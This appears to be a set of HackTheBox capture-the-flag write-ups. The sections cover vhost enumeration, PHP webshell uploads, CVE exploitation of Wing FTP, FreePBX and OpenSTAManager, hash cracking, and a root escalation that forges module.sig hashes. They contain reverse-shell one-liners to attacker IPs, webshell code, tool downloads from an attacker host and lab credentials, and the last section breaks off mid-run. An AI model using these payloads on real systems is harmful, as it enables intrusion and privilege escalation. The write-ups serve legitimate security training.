+| **Focus** | VHost enumeration, S3 bucket fingerprinting, writable bucket → PHP webshell RCE |
+
+> Educational write-up of a retired HackTheBox lab machine. Substitute your own target IP where shown.
+
+---
+
+## 1. Reconnaissance
+
+Map the host so the name-based site resolves:
+
+```bash
+sudo subl /etc/hosts        # add: <target-ip>  thetoppers.htb
+```
+
+> Editing `/etc/hosts` lets you resolve a hostname to an IP locally, so name-based virtual hosts (and the site's own links) load correctly.
+
+---
+
+## 2. Virtual Host Enumeration
+
+Fuzz for virtual hosts. `gobuster vhost` is used for subdomains (whereas `gobuster dir` is for directories). On newer Gobuster versions you must add `--append-domain` or it errors out:
+
+```bash
+gobuster vhost -u http://thetoppers.htb \
+  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt \
+  --append-domain
+```
+
+```
+s3.thetoppers.htb
+```
+
+Add the discovered subdomain to `/etc/hosts` as well:
+
+```
+<target-ip>  thetoppers.htb s3.thetoppers.htb
+```
+
+(`ffuf` would work equally well for this step.)
+
+---
+
+## 3. Fingerprinting the S3 Subdomain
+
+Look for files on the subdomain, then identify the technology:
+
+```bash
+gobuster dir -u http://s3.thetoppers.htb/ \
+  -w /usr/share/wordlists/dirb/common.txt -x php,txt
+
+nikto -host http://s3.thetoppers.htb
+```
+
+The scan reveals the subdomain is an **Amazon S3 / S3-compatible** endpoint (a local S3 service such as LocalStack). That means an AWS CLI can talk to it directly.
+
+---
+
+## 4. Accessing the Bucket
+
+Configure the AWS CLI — since this is a local/mock S3, any dummy values are accepted:
+
+```bash
+aws configure
+# AWS Access Key ID:     test
+# AWS Secret Access Key: test
+# region / output:       (anything)
+```
+
+List the bucket via the custom endpoint:
+
+```bash
+aws --endpoint=http://s3.thetoppers.htb s3 ls s3://thetoppers.htb
+```
+
+The objects in this bucket are the very files served by `http://thetoppers.htb` — the website is hosted out of the bucket. Crucially, the bucket is **writable**, so anything uploaded becomes web-accessible on the main site.
+
+---
+
+## 5. Webshell Upload → RCE
+
+Create a minimal PHP command webshell:
+
+```bash
+echo '<?php system($_GET["cmd"]); ?>' > shell.php
+```
+
+Upload it into the bucket:
+
+```bash
+aws --endpoint=http://s3.thetoppers.htb s3 cp shell.php s3://thetoppers.htb/shell.php
+```
+
+Because the bucket backs the website, the shell is now reachable on the main domain. Execute commands through the `cmd` parameter:
+
+```bash
+# list the parent directory
+http://thetoppers.htb/shell.php?cmd=ls+../
+
+# read the flag
+http://thetoppers.htb/shell.php?cmd=cat+../flag.txt
+```
+
+The flag is returned in the response.
+
+
+# HackTheBox — WingData Write-up
+
+| | |
+|---|---|
+| **Platform** | HackTheBox |
+| **Machine** | WingData |
+| **OS** | Linux |
+| **Domain** | `wingdata.htb` |
+| **Focus** | VHost discovery, Wing FTP Server RCE (CVE-2025-47812), credential extraction & cracking, sudo script privilege escalation |
+
+> Educational write-up of a HackTheBox lab machine. Substitute your own target IP and tun0 address where shown.
+
+---
+
+## 1. Reconnaissance
+
+Map the host first, then enumerate:
+
+```bash
+sudo subl /etc/hosts        # add: <target-ip>  wingdata.htb
+```
+
+Run directory and vhost discovery against the main site:
+
+```bash
+gobuster dir   -u http://wingdata.htb -w <wordlist>
+gobuster vhost -u http://wingdata.htb -w <subdomain-wordlist> --append-domain
+```
+
+The main site itself yields nothing useful directly. However, the page has a **Client Panel** link, and clicking it redirects to:
+
+```
+http://ftp.wingdata.htb
+```
+
+Add that subdomain to `/etc/hosts` as well:
+
+```
+<target-ip>  wingdata.htb ftp.wingdata.htb
+```
+
+---
+
+## 2. Fingerprinting the FTP Web Service
+
+Opening `http://ftp.wingdata.htb` reveals a **Wing FTP Server** web interface, version **7.4.3**.
+
+That version is affected by a critical vulnerability — **CVE-2025-47812**.
+
+> **CVE-2025-47812** affects Wing FTP Server versions prior to the patched release. It stems from improper handling of **NULL bytes** in the `/loginok.html` endpoint when processing the `username` parameter, allowing injection of arbitrary **Lua** code into the user session file. Successful exploitation lets an **unauthenticated** attacker execute arbitrary commands on the server — as `root` on Linux (or `NT AUTHORITY\SYSTEM` on Windows).
+
+---
+
+## 3. Foothold — Exploiting CVE-2025-47812
+
+The cleanest route is the Metasploit module for this CVE.
+
+```bash
+msfconsole
+```
+
+```
+msf6 > search cve-2025-47812
+msf6 > use <module-path-from-search>
+msf6 > set RHOSTS ftp.wingdata.htb
+msf6 > set LHOST tun0
+msf6 > set LPORT 4444
+msf6 > run
+```
+
+The exploit fires the Lua injection and returns a session.
+
+### Stabilize the shell
+
+Upgrade the basic session to an interactive TTY:
+
+```bash
+python3 -c 'import pty; pty.spawn("/bin/bash")'
+```
+
+---
+
+## 4. Local Enumeration
+
+Inspect local accounts:
+
+```bash
+cat /etc/passwd
+```
+
+```
+wacky:x:1001:1001::/home/wacky:/bin/bash
+```
+
+The `wacky` account is the next target. Wing FTP stores its per-user configuration (including credential material) under its data directory:
+
+```bash
+cd /opt/wftpserver/Data/1/users
+ls -al
+```
+
+```
+anonymous.xml
+john.xml
+maria.xml
+steve.xml
+wacky.xml
+```
+
+Each `.xml` file holds a user's stored password hash.
+
+---
+
+## 5. Cracking the Hashes
+
+Pull the password hash out of each `*.xml` user-config file and collect them:
+
+```bash
+# copy each hash value into hashes.txt
+cat *.xml | grep -i password    # locate the hash field in each file
+```
+
+Then crack with John (or hashcat) against `rockyou`:
+
+```bash
+john --wordlist=/usr/share/wordlists/rockyou.txt hashes.txt
+# or:  hashcat -m <mode> hashes.txt /usr/share/wordlists/rockyou.txt
+```
+
+This recovers a valid plaintext password (notably for `wacky`).
+
+---
+
+## 6. User Access
+
+Use the cracked credentials to log in over SSH:
+
+```bash
+ssh wacky@wingdata.htb
+```
+
+From here the **user flag** is readable in the user's home directory.
+
+---
+
+## 7. Privilege Escalation
+
+Check sudo rights:
+
+```bash
+sudo -l
+```
+
+`wacky` can run a custom binary/script as root — something under `/usr/bin/` that looks out of place. Inspect it:
+
+```bash
+cat /usr/bin/<sudo-allowed-script>
+```
+
+It turns out to be a **Python 3 script**. Review its logic for an exploitable flaw — common patterns in these custom root scripts include:
+
+- importing a module from a writable path (hijack via `PYTHONPATH` or a local module file),
+- calling out to a subprocess/command without an absolute path (`$PATH` hijack),
+- reading from or writing to an attacker-controllable file,
+- `eval`/`exec` on user-influenced input.
+
+Abuse whichever weakness the script exposes while it runs as root to obtain a root shell, after which the **root flag** is accessible.
+
+
+# HackTheBox — Connected — Full Writeup (User → Root)
+
+**OS:** Linux (CentOS 7)
+**Difficulty:** Medium
+**Season:** HTB Season 11
+**Stack:** FreePBX 16.0.40.7, Apache 2.4.6, PHP 7.4.16, OpenSSH 7.4
+**Chain:** CVE-2025-57819 (unauth SQLi → RCE) → reverse shell as `asterisk` → incron + `module.sig` signature-bypass → root
+
+> This writeup includes the **dead ends** as well as the working path, because the wrong turns are where most of the learning is. Search for the "DEAD END" markers to see what *didn't* work and why.
+
+---
+
+## 1. Connectivity & Recon
+
+### Initial nmap — everything filtered
+
+```bash
+nmap -p- --min-rate 5000 10.129.5.255 -Pn
+```
+```
+All 65535 scanned ports ... are in ignored states.
+Not shown: 65520 filtered tcp ports (no-response), 15 filtered tcp ports (host-unreach)
+```
+
+`host-unreach` in the results is the tell — packets weren't being dropped at the target, they were being rejected by the gateway. UDP was also blank:
+
+```bash
+sudo nmap -sU --top-ports 100 10.129.5.255 -Pn
+# All 100 ... open|filtered
+```
+
+### Diagnosing the routing
+
+```bash
+ip a show tun0          # tunnel up, inet 10.10.x.x
+ip route show           # 10.129.0.0/16 via 10.10.16.1 dev tun0  (route present)
+ping -c 3 10.10.10.2    # gateway reachable
+traceroute -n 10.129.5.255
+# hop 6: 10.10.16.1 ... !H   <- Host Unreachable from the gateway
+```
+
+The `!H` meant the machine itself was unreachable at that moment — a machine reset / fresh spawn fixed it. **The IP changes on every respawn** (we saw `10.129.5.255`, `.7.237`, `.10.36`, `.24.100` across the session), so `/etc/hosts` has to be updated each time.
+
+> **Note on timeouts later in the box:** intermittent connection timeouts during web exploitation can be an **MTU mismatch** between the VPN tunnel and the target, not the app blocking you. Fix:
+> ```bash
+> sudo ip link set dev tun0 mtu 1200
+> ```
+
+### Hostname resolution
+
+The server 301-redirects everything to `connected.htb`, so add it to hosts:
+
+```bash
+echo "10.129.x.x connected.htb" | sudo tee -a /etc/hosts
+```
+
+A `curl -v` to a path showed the redirect target clearly:
+```
+< HTTP/1.1 301 Moved Permanently
+< Location: http://connected.htb/...
+< Server: Apache/2.4.6 (CentOS) OpenSSL/1.0.2k-fips PHP/7.4.16
+```
+
+Logging into `/admin/config.php` confirmed the version in the page footer: **FreePBX 16.0.40.7**.
+
+---
+
+## 2. Initial Access — CVE-2025-57819
+
+**CVE-2025-57819** is an unauthenticated SQL injection in the FreePBX Endpoint Manager (`/admin/ajax.php`) that allows RCE. The public watchTowr PoC injects a malicious cron job into the `cron_jobs` table; the cron writes a PHP webshell into the webroot, which becomes reachable after ~1–2 minutes.
+
+### DEAD END #1 — DNS resolution failure
+
+First run failed because the script's target hostname wasn't resolvable:
+
+```
+socket.gaierror: [Errno -2] Name or service not known
+... Failed to resolve 'freepbx.lab.local'
+```
+
+**Fix:** point the script at the real, hosts-mapped name (`http://connected.htb`), not a placeholder.
+
+### Successful exploitation
+
+```bash
+python3 watchTowr-vs-FreePBX-CVE-2025-57819.py -H http://connected.htb
+```
+```
+[+] Sending exploit request
+[+] Waiting 2 minutes for DAG script to be created
+[+] VULNERABLE - webshell found: http://connected.htb/this-is-an-ioc-not-actually-watchTowr-<id>.php?cmd=hostname
+```
+
+**The webshell `<id>` is randomized on every run** — copy the exact one the script prints (we burned time using a stale ID and 404'd).
+
+### Verify RCE
+
+```bash
+curl "http://connected.htb/this-is-an-ioc-not-actually-watchTowr-<id>.php?cmd=id"
+# uid=999(asterisk) gid=1000(asterisk) groups=1000(asterisk)
+```
+
+### DEAD END #2 — trying the EDB "authenticated RCE" PHP exploit
+
+We briefly chased EDB-52031 (`/admin/ajax.php?module=api&command=generatedocs`). It needs a **valid authenticated PHPSESSID**:
+
+```
+{"error":"ajaxRequest declined - Referrer"}   # wrong Referer header
+{"error":"Not Authenticated"}                  # guest session, no privileges
+401 {"error":"Not Authenticated"}
+```
+
+The session key visible in the login page source was an **unauthenticated** guest session, so it never had the privileges this exploit needs. Abandoned — the watchTowr webshell was already working.
+
+> Side note: `php config.php` failed with `Call to undefined function curl_init()` — the box-side approach needed `php-curl`. We rewrote it in Python instead, but it was a dead end anyway.
+
+---
+
+## 3. Foothold & User Flag
+
+### Reverse shell via the webshell
+
+```bash
+# Terminal 1 (Kali)
+nc -lvnp 4444
+
+# Terminal 2 — trigger callback (use YOUR current tun0 IP)
+curl "http://connected.htb/this-is-an-ioc-not-actually-watchTowr-<id>.php?cmd=bash+-c+'bash+-i+>%26+/dev/tcp/10.10.16.192/4444+0>%261'"
+```
+
+Caught a shell as `asterisk`.
+
+### TTY upgrade
+
+`Ctrl+Z` didn't behave in this environment, so the reliable upgrade was:
+```bash
+script /dev/null -c bash
+export TERM=xterm
+```
+
+### User flag
+
+```bash
+find / -name "user.txt" 2>/dev/null
+# /home/asterisk/user.txt
+cat /home/asterisk/user.txt
+```
+
+---
+
+## 4. Privilege Escalation Enumeration
+
+### Situational awareness
+```bash
+id                                   # asterisk, uid 999
+uname -a                             # 3.10.0-1160.el7.x86_64 (CentOS 7)
+cat /etc/passwd | grep -v nologin    # root, asterisk, _laurel
+```
+
+### sudo (needs a TTY)
+```bash
+sudo -l
+# "sudo: no tty present and no askpass program specified"  -> needs the script /dev/null trick
+# after TTY upgrade: prompted for password we don't have -> not viable
+```
+
+### SUID / capabilities / cron
+```bash
+find / -perm -4000 2>/dev/null
+# notable: pkexec, incrontab (both SUID root), plus standard set
+
+getcap -r / 2>/dev/null
+# nothing that grants setuid to a scripting interpreter
+
+cat /etc/crontab
+ls /etc/cron.d/            # 0hourly, cron-updates, raid-check, sysstat
+cat /var/spool/cron/root   # empty / not readable
+```
+
+### Credentials in config
+```bash
+cat /etc/freepbx.conf
+# AMPDBUSER = freepbxuser
+# AMPDBPASS = mZzDpAGKTmPJ
+# AMPDBHOST = localhost / AMPDBNAME = asterisk
+
+cat /home/asterisk/.bash_history
+# su root      <- someone tried it; the DB pass does NOT work for root
+```
+
+### Interesting root processes
+```bash
+ps aux | grep root
+# root ... /usr/bin/python3.6 -m aiohttp.web aiovega.web:app_factory -H 127.0.0.1 -P 4000
+# root ... /usr/sbin/incrond                     <- the eventual privesc engine
+# root ... /bin/sh /usr/sbin/safe_asterisk
+```
+
+### LinPEAS
+```bash
+# Kali
+wget https://github.com/carlospolop/PEASS-ng/releases/latest/download/linpeas.sh
+python3 -m http.server 8080
+# Target
+curl http://10.10.16.192:8080/linpeas.sh -o /tmp/linpeas.sh
+chmod +x /tmp/linpeas.sh
+/tmp/linpeas.sh | tee /tmp/out.txt
+```
+Key hits: `asterisk`-group-writable files under `/etc/asterisk` and `/etc/amportal.conf`, a root-owned `dialplan-exec` binary, and the incron config.
+
+### The incron config (the real lead)
+```bash
+cat /etc/incron.d/*
+```
+```
+/var/spool/asterisk/sysadmin/vpnget            IN_CLOSE_WRITE /usr/sbin/sysadmin_openvpn -d
+/var/spool/asterisk/sysadmin/update_system_cron IN_CLOSE_WRITE /usr/sbin/sysadmin_update_set_cron
+/var/spool/asterisk/sysadmin/portmgmt_setup    IN_CLOSE_WRITE /usr/sbin/sysadmin_portmgmt
+... (more sysadmin triggers) ...
+/usr/local/asterisk/incron      IN_CLOSE_WRITE                /usr/bin/sysadmin_manager --local $#
+/var/spool/asterisk/incron      IN_MODIFY,IN_ATTRIB,IN_CLOSE_WRITE /usr/bin/sysadmin_manager $#
+```
+
+`incrond` runs as **root**. Writing into a watched directory makes root execute `sysadmin_manager` with the filename as an argument.
+
+### Reading the dispatcher (plaintext, not ioncube)
+```bash
+cat /usr/bin/sysadmin_manager
+```
+Crucial logic (paraphrased from the source):
+- Filename format `module_hook` or `module.hook.params`.
+- For a normal module: `$sigfile = .../modules/$module/module.sig`, `$hookfile = .../modules/$module/hooks/$hook`.
+- Verifies the `.sig`'s GPG signature and that it was `signedwith` a **whitelisted key**.
+- Then checks `hash_file('sha256', $hookfile)` **matches the hash recorded inside `module.sig`**.
+- Sanitizes params, checks `is_executable`, then `system("$hookfile $params")` **as root**.
+
+The hashes-inside-the-sig check is the crux: it's an integrity check where **the defender's hash database lives in a file the attacker can write**.
+
+---
+
+## 5. Dead Ends (and why they failed)
+
+These ate the most time. Documented so you recognize and skip them faster next time.
+
+### DEAD END #3 — PwnKit (CVE-2021-4034)
+`polkit-0.112` is in the vulnerable range, so this looked perfect.
+```bash
+rpm -qa | grep polkit            # polkit-0.112-26.el7_9.1
+curl http://10.10.16.192:8080/PwnKit -o PwnKit; chmod +x PwnKit; ./PwnKit
+# "Failed to copy file: File exists" / silently no shell
+./PwnKit32
+# bad ELF interpreter: /lib64/ld-linux.so.2 (32-bit loader missing)
+```
+Never escalated. The intended path wasn't a kernel/polkit exploit — chasing the "obvious" CVE was a detour. **Lesson: a matching version number is not a working exploit.**
+
+### DEAD END #4 — `su root` with the DB password
+```bash
+su root      # password: mZzDpAGKTmPJ  -> Authentication failure
+```
+Config passwords aren't always reused for root. Quick to test, fine to try, but it wasn't the path.
+
+### DEAD END #5 — PATH hijack on `which amportal`
+`sysadmin_amportal_restart` (triggered by the `amportal_restart` incron file) runs:
+```sh
+export PATH=$PATH:/usr/local/sbin/:/usr/local/bin/
+`which amportal` restart
+```
+`amportal` doesn't exist, so the idea was to plant a malicious `amportal` in a PATH dir. But:
+```bash
+ls -ld /usr/local/sbin /usr/local/bin /usr/sbin /usr/bin   # all root-owned, NOT writable
+```
+Nothing in PATH was writable, so we couldn't plant the binary. Dead end.
+
+### DEAD END #6 — creating the missing `sysadmin_portmgmt`
+The `portmgmt_setup` incron rule points at `/usr/sbin/sysadmin_portmgmt`, which doesn't exist. Idea: create it.
+```bash
+touch /usr/sbin/sysadmin_portmgmt   # Permission denied  (/usr/sbin not writable)
+```
+Dead end.
+
+### DEAD END #7 — sourced files (`/etc/rc.d/init.d/functions`)
+A hint said "root sources a writable file." The sysadmin restart scripts do `. /etc/rc.d/init.d/functions`:
+```bash
+echo test >> /etc/rc.d/init.d/functions   # Permission denied  (root-owned)
+```
+Not writable. Dead end.
+
+### DEAD END #8 — `/etc/amportal.conf` injection
+It *is* writable by the asterisk group:
+```bash
+ls -la /etc/amportal.conf            # -rw-rw---- asterisk asterisk
+echo test >> /etc/amportal.conf; echo $?   # 0  (writable)
+```
+But `sysadmin_update_set_cron` only **reads** it with `file()` + `explode('=', ...)` — it parses key=value, it does **not** source or execute it. No code execution. Dead end.
+
+### DEAD END #9 — the `aiovega` service on :4000
+Root-owned aiohttp app on localhost. Looked juicy.
+```bash
+curl http://127.0.0.1:4000/      # {"status":400,"message":"Vega to proxy to isn't specified"}
+ls /usr/lib/python3.6/site-packages/aiovega/   # config.py, shell.py, web/, ...
+```
+It's a config proxy for a physical Vega VoIP device. With no device to talk to, there was no reachable code-exec path from our position. Interesting rabbit hole, not the route.
+
+### DEAD END #10 — ioncube-encrypted hooks
+The juicy-looking hooks (`update-timezone`, `vega-bridge-hook`, `freepbx_installer`, `includes.php`) are all **ionCube-encrypted** PHP — opaque blobs. Can't read or trivially tamper. The GPG-verification logic we needed was instead in the **plaintext** `sysadmin_manager`.
+
+### THE PROOF-OF-CONCEPT THAT REDIRECTED EVERYTHING
+After all the guessing, one five-second test confirmed the real mechanism:
+```bash
+echo test > /usr/local/asterisk/incron/SYSTEM.test
+sleep 3
+ls -la /usr/local/asterisk/incron/
+# directory empty again -> root (sysadmin_manager) consumed & deleted the file
+```
+**This is the single most useful command in the whole box.** It *proved* a root process acts on a directory we can write to. Everything before this was theory; this was evidence. Test the trigger before theorizing the exploit.
+
+---
+
+## 6. The Working Root Exploit — incron + module.sig signature bypass
+
+### The idea
+`sysadmin_manager` trusts the SHA-256 hashes stored **inside `module.sig`** to detect hook tampering. But for many modules, **both** the hook file **and** `module.sig` are writable by `asterisk`. So:
+
+1. Overwrite a legitimate hook with a reverse shell.
+2. Recompute its SHA-256.
+3. Rewrite the hash entry inside `module.sig` to match.
+4. Drop a file into the incron-watched dir to make root run the hook.
+
+The GPG signature on the `.sig` wrapper still validates (you're not touching the signature itself / it's a legitimately signed module), and the hash comparison passes because you control both sides.
+
+### Confirm a writable hook + its sig
+```bash
+find /var/www/html/admin/modules/*/hooks/ -writable 2>/dev/null
+# ... /ucp/hooks/logrotate  (writable, asterisk-owned)
+ls -la /var/www/html/admin/modules/ucp/module.sig   # asterisk-owned, writable
+```
+
+### Step 1 — back up and overwrite the hook
+```bash
+cp /var/www/html/admin/modules/ucp/hooks/logrotate \
+   /var/www/html/admin/modules/ucp/hooks/logrotate.bak
+
+cat > /var/www/html/admin/modules/ucp/hooks/logrotate << 'EOF'
+#!/bin/bash
+bash -i >& /dev/tcp/10.10.17.113/4445 0>&1
+EOF
+
+chmod +x /var/www/html/admin/modules/ucp/hooks/logrotate   # is_executable() is checked
+```
+
+### Step 2 — recompute the hash
+```bash
+NEW_HASH=$(sha256sum /var/www/html/admin/modules/ucp/hooks/logrotate | awk '{print $1}')
+echo "$NEW_HASH"
+# 8fb9a8635ce604875a5a870706e89125540568b68a7237631597eac6233b6aec
+```
+
+### Step 3 — patch module.sig
+
+> **GOTCHA WE HIT:** the first attempt used `$8fb9a8...` — a literal `$` in front of the hash. Bash expanded `$8` as a positional parameter (empty), corrupting the substitution. **Use the variable name, not `$<literal-hash>`.**
+
+```bash
+# WRONG (what tripped us up):
+# sed -i "s#hooks/logrotate = .*#hooks/logrotate = $8fb9a8...#" .../module.sig
+
+# RIGHT:
+sed -i "s#hooks/logrotate = .*#hooks/logrotate = $NEW_HASH#" \
+   /var/www/html/admin/modules/ucp/module.sig
+
+# ALWAYS verify the line actually got the real hash:
+grep "hooks/logrotate" /var/www/html/admin/modules/ucp/module.sig
+```
+If the `grep` shows your hash, the integrity check will pass. If the file uses a different delimiter/format, inspect it first (`cat .../module.sig | grep -i logrotate`) and adjust the `sed` pattern.
+
+### Step 4 — trigger incron
+```bash
+# Kali listener for the ROOT shell
+nc -lvnp 4445
+
+# On target — filename is module.hookname
+touch /var/spool/asterisk/incron/ucp.logrotate
+```
+
+incron fires → root runs `sysadmin_manager ucp.logrotate` → verifies sig + matching hash → `system()` runs your hook → **root reverse shell on 4445**.
+
+---
+
+## 7. Flags
+```bash
+# user
+cat /home/asterisk/user.txt
+
+# root (after catching the 4445 shell)
+id            # uid=0(root)
+cat /root/root.txt
+# 600e534af8f4d69c70a0291707a445ad
+```
+
+---
+
+## 8. Lessons Learned
+
+1. **Test the trigger before theorizing the exploit.** The `echo test > /usr/local/asterisk/incron/SYSTEM.test` → file-deleted check proved the mechanism in 5 seconds and would have saved the PwnKit / PATH-hijack / portmgmt / functions / amportal.conf detours.
+
+2. **A matching version number ≠ a working exploit.** polkit 0.112 *looked* like guaranteed PwnKit; it never escalated. Don't anchor on the obvious CVE.
+
+3. **Integrity checks are only as trustworthy as the location of the hash database.** When an app verifies a file against a hash stored in *another writable file*, controlling both defeats the check entirely. This is the heart of this box.
+
+4. **incron / inotify watchers running as root over user-writable paths are a privesc class.** Any directory a root file-watcher monitors that you can write to is an execution primitive — go read what the handler does.
+
+5. **Operational gotchas that cost real time:**
+   - HTB IPs change on respawn — update `/etc/hosts` every time; the watchTowr webshell `<id>` is randomized per run.
+   - Connection timeouts during web exploit can be **MTU** (`sudo ip link set dev tun0 mtu 1200`), not the app.
+   - `script /dev/null -c bash` is a reliable TTY upgrade when `Ctrl+Z`/`stty` is awkward.
+   - In bash, `$NAME` expands a variable; `$<literal>` tries to expand the literal as a variable. The errant `$` in front of the hash silently corrupted the `sed`.
+
+
+# Enigma HTB — Complete Command Reference
+
+Every command we ran during the engagement, in order, with an explanation of what it does, why we ran it, and what happened (including the failures). Placeholders: `$TARGET` = box IP, `$TUN0` = your VPN IP (`10.10.16.181`), `$LPORT` = listener port (`9001`).
+
+---
+
+## Phase 1 — Enumeration
+
+### Virtual host fuzzing (FAILED — but educational)
+
+```bash
+ffuf -u http://10.129.87.9/ -H "Host: FUZZ.enigma.htb" \
+  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt
+```
+
+**What it does:** `ffuf` is a web fuzzer. `-u` is the target URL. `-H "Host: FUZZ.enigma.htb"` sends the `Host` header with `FUZZ` replaced by each line of the wordlist — this is **virtual host (vhost) fuzzing**, testing whether the server responds differently for different subdomain names all served off the same IP. `-w` is the wordlist.
+
+**Why:** to find hidden subdomains like `admin.enigma.htb`.
+
+**Result:** every response was the same size, so the results were noise.
+
+---
+
+```bash
+ffuf -u http://enigma.htb/ -H "Host: FUZZ.enigma.htb" \
+  -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt -fs 154
+```
+
+**What's new:** `-fs 154` = **filter size 154**. It hides every response that's exactly 154 bytes (the "default page for a host that doesn't exist"). Only genuinely different responses survive.
+
+**Result:** everything was 154 bytes, so this filtered out *all* results → empty. The real vhosts (`mail001`, `support_001`) simply aren't in this wordlist (numeric suffix / underscore), so brute force can't find them.
+
+**Filter flag reference:**
+- `-fs <n>` — filter by response size
+- `-fw <n>` — filter by word count
+- `-fl <n>` — filter by line count
+- `-fc <code>` — filter by HTTP status code
+- `-ac` — auto-calibrate (ffuf figures out the baseline noise itself)
+
+---
+
+```bash
+gobuster vhost -u http://enigma.htb -w /usr/share/seclists/Discovery/DNS/subdomains-top1million-20000.txt --append-domain
+```
+
+**What it does:** same idea as the ffuf vhost scan but with `gobuster`. `vhost` mode fuzzes the Host header; `--append-domain` appends `enigma.htb` to each wordlist entry so it tests `word.enigma.htb`.
+
+**Result:** also empty (same reason). This confirmed vhost fuzzing was a dead-end and the foothold was elsewhere.
+
+---
+
+### Port scan
+
+```bash
+nmap -Pn -T4 -sC -sV -p- --min-rate 2000 10.129.87.9
+```
+
+**Flag by flag:**
+- `-Pn` — skip host discovery (assume it's up; HTB blocks ping)
+- `-T4` — aggressive timing (faster)
+- `-sC` — run default NSE scripts
+- `-sV` — service/version detection
+- `-p-` — scan **all** 65535 ports
+- `--min-rate 2000` — send at least 2000 packets/sec (speed)
+
+**Result:** found 22 (SSH), 80 (HTTP/nginx), 110/995 (POP3), 111 (rpcbind), 143/993 (IMAP), 2049 (NFS), and RPC high ports. The presence of **NFS + rpcbind** was the real signpost.
+
+---
+
+## Phase 2 — NFS
+
+### RPC service discovery
+
+```bash
+rpcinfo -p 10.129.87.9
+```
+
+**What it does:** queries `rpcbind` (port 111) and dumps its registration table — every RPC program, its version, protocol, and the port it's on. rpcbind is the "directory service": RPC services (like mountd, nfs) grab random high ports at startup and register with rpcbind so clients can find them.
+
+**Result:** confirmed `mountd`, `nfs` (100003 on 2049), `status`, `nlockmgr` are live.
+
+---
+
+### List NFS exports
+
+```bash
+showmount -e 10.129.87.9
+```
+
+**What it does:** asks the `mountd` service (found via rpcbind) for the export list — the directories the NFS server is sharing and who's allowed.
+
+**Result:**
+```
+/srv/nfs/onboarding *
+```
+The `*` means no client/IP restriction — anyone can mount it.
+
+---
+
+### Mount the share
+
+```bash
+mkdir -p /tmp/nfs
+sudo mount -t nfs -o vers=3 10.129.87.9:/srv/nfs/onboarding /tmp/nfs
+```
+
+**What it does:** `mkdir` creates a local mount point. `mount -t nfs` mounts the remote export there. `-o vers=3` forces NFS protocol version 3 (v3 uses simple UID-based trust, handy for the classic privilege trick). The syntax is `IP:/remote/path  /local/path`.
+
+**If v3 fails:** try `-o vers=4`, or drop the option.
+
+**NFS security note (not needed here, but worth knowing):** in NFSv3 the server trusts whatever UID your client claims. If a file is owned by UID 1001 and you can't read it, create a local user with UID 1001 (or `sudo`), and the server serves it.
+
+---
+
+### Inspect and read the file
+
+```bash
+ls -la /tmp/nfs
+find /tmp/nfs -type f 2>/dev/null
+```
+
+**What it does:** `ls -la` lists everything with permissions. `find ... -type f` recursively lists files only; `2>/dev/null` hides permission-denied noise.
+
+**Result:** one file, `New_Employee_Access.pdf`, `-rw-r--r--` (world-readable).
+
+```bash
+cp /tmp/nfs/New_Employee_Access.pdf ~/
+pdftotext ~/New_Employee_Access.pdf -
+```
+
+**What it does:** copies the PDF off the share, then `pdftotext ... -` extracts its text to stdout (the trailing `-` means "print to terminal"). `cat` on a PDF would spew binary; `pdftotext` gives readable text. (`strings file.pdf` is a cruder fallback.)
+
+**Result — leaked creds:**
+```
+Username: kevin
+Password: Enigma2024!
+URL: http://mail001.enigma.htb
+```
+
+---
+
+## Phase 3 — Webmail / IMAP
+
+### Add the discovered vhost
+
+```bash
+echo "10.129.87.9  enigma.htb mail001.enigma.htb" | sudo tee -a /etc/hosts
+```
+
+**What it does:** maps the hostnames to the IP so your browser/curl can resolve `mail001.enigma.htb`. `tee -a` appends to `/etc/hosts` (needs sudo).
+
+---
+
+### Drive IMAP with curl (instead of the web UI)
+
+```bash
+curl -s -k --url "imaps://10.129.87.9/" --user "kevin:Enigma2024!"
+```
+
+**Flag by flag:**
+- `-s` — silent (no progress bar)
+- `-k` — ignore TLS cert errors (self-signed cert on the box)
+- `--url "imaps://..."` — connect over IMAPS (IMAP-over-TLS, port 993)
+- `--user "kevin:Enigma2024!"` — login credentials
+
+**Result:** lists Kevin's mail folders (INBOX, Sent, Trash).
+
+```bash
+curl -s -k --url "imaps://10.129.87.9/INBOX;MAILINDEX=1" --user "kevin:Enigma2024!"
+```
+
+**What's new:** `INBOX;MAILINDEX=1` fetches message #1 from the INBOX.
+
+**Result:** welcome email from **sarah@enigma.htb** — reveals a second user exists.
+
+> **Rabbit-hole avoided:** Roundcube here is 1.6.16 (patched). Don't chase a Roundcube CVE — the point is the reused password.
+
+The same password reused for Sarah gets into her mailbox, which contains:
+```
+Re: OpenSTAManager Access Request
+URL: http://support_001.enigma.htb
+Username: admin
+Password: Ne3s4rtars78s
+```
+
+---
+
+## Phase 4 — OpenSTAManager RCE (CVE-2026-38751)
+
+### Add the third vhost
+
+```bash
+echo "10.129.87.9 support_001.enigma.htb" | sudo tee -a /etc/hosts
+```
+
+---
+
+### Dead-end: hand-built module ZIP (FAILED)
+
+```bash
+mkdir -p /tmp/evil/shell && cd /tmp/evil
+cat > shell/shell.php <<'EOF'
+<?php system($_GET['cmd']); ?>
+EOF
+zip -r evil.zip shell/
+curl "http://support_001.enigma.htb/modules/shell/shell.php?cmd=id"
+```
+
+**What it does:** builds a webshell PHP file (`system($_GET['cmd'])` runs any command passed as `?cmd=`), zips it, and tries to reach it. The `<<'EOF' ... EOF` is a **heredoc** — writes multi-line text into a file.
+
+**Result:** 404. Two reasons:
+1. No `MODULE` descriptor in the ZIP → the loader rejects it.
+2. Wrong extract path — the module directory is derived from the folder name inside the ZIP.
+
+Correct structure (from the PoC):
+```
+update.zip
+└── run/
+    ├── MODULE
+    └── evil.php          -> ends up at /modules/run/evil.php
+```
+
+---
+
+### Working exploit: clone and run the PoC
+
+```bash
+git clone https://github.com/Mkps/CVE-2026-38751-OpenSTAManager-Arbitrary-File-Upload-PoC
+cd CVE-2026-38751-OpenSTAManager-Arbitrary-File-Upload-PoC
+python3 cve-2026-38751.py admin Ne3s4rtars78s http://support_001.enigma.htb --lhost 10.10.16.181 --lport 9001
+```
+
+**What it does:** downloads the PoC, then runs it with positional args `username password target_url` plus `--lhost/--lport` for the reverse shell. Internally it: logs in → activates module updates → uploads a malicious ZIP module (with a valid `MODULE` descriptor + PHP payload) → tries to fire a reverse shell.
+
+**Result:**
+```
+[INFO] Login successful for user admin
+[INFO] Successfully activated module updates
+[INFO] resp is 500                <- EXPECTED (extraction error after payload lands)
